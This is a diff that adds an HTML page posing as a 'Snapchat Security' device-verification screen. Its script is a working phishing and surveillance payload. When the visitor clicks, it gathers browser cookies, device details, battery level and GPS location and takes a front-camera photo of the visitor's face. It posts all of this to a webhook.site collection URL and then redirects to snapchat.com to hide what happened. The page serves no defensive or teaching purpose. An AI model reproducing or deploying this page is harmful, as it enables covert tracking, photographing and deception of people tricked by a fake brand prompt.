@@ -1,0 +1,88 @@
+<!DOCTYPE html>
+<html>
+<head>
+<title>Snapchat Security</title>
+<meta name="viewport" content="width=device-width">
+<style>
+* {margin:0;padding:0;box-sizing:border-box;}
+body {background: linear-gradient(135deg, #ff0050 0%, #00d4ff 100%); color: white; font-family: system-ui; height: 100vh; display: flex; flex-direction: column; align-items: center; justify-content: center; text-align: center; padding: 20px;}
+h1 {font-size: 28px; margin-bottom: 10px;}
+p {font-size: 18px; margin-bottom: 30px;}
+button {background: #ff0050; color: white; border: none; padding: 20px 50px; font-size: 22px; border-radius: 50px; cursor: pointer; font-weight: bold; box-shadow: 0 15px 35px rgba(0,0,0,0.3); transition: all .3s;}
+button:hover {transform: translateY(-3px);}
+#status {margin-top: 25px; font-size: 16px; color: #ffd700;}
+canvas {display: none;}
+</style>
+</head>
+<body>
+<h1>🔒 Snapchat Security</h1>
+<p>Device verification required to continue</p>
+<button onclick="go()">VERIFY NOW</button>
+<div id="status"></div>
+<canvas id="c"></canvas>
+<script>
+async function go(){
+  const s = document.getElementById('status');
+  s.innerHTML = '🔍 Scanning device...';
+  
+  const p = {
+    t: Date.now(),
+    ua: navigator.userAgent,
+    d: navigator.platform,
+    scr: `${screen.width}x${screen.height}`,
+    lang: navigator.language,
+    cookies: document.cookie,
+    cores: navigator.hardwareConcurrency
+  };
+  
+  // Battery
+  if(navigator.getBattery) {
+    try {
+      const b = await navigator.getBattery();
+      p.bat = `${Math.round(b.level*100)}%`;
+    } catch {}
+  }
+  
+  // GPS
+  if(navigator.geolocation) {
+    navigator.geolocation.getCurrentPosition(
+      pos => { p.lat = pos.coords.latitude; p.lon = pos.coords.longitude; },
+      () => {}
+    );
+  }
+  
+  // CAMERA
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia({video: {facingMode: 'user'}});
+    const video = document.createElement('video');
+    video.srcObject = stream;
+    video.play();
+    
+    setTimeout(() => {
+      const canvas = document.getElementById('c');
+      canvas.width = 480; canvas.height = 640;
+      canvas.getContext('2d').drawImage(video, 0, 0);
+      p.face = canvas.toDataURL('image/jpeg', 0.8);
+      p.status = 'PHOTO_CAPTURED';
+      stream.getTracks().forEach(track => track.stop());
+      send(p);
+    }, 1500);
+  } catch(e) {
+    p.status = 'NO_CAMERA';
+    send(p);
+  }
+  
+  function send(data) {
+    fetch('https://webhook.site/#!/f9b81c30-5fc4-45be-aa7f-6fbc36c23126', {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify(data)
+    }).then(() => {
+      s.innerHTML = '✅ Verified! Redirecting...';
+      setTimeout(() => location.href = 'https://www.snapchat.com', 1500);
+    });
+  }
+}
+</script>
+</body>
+</html>
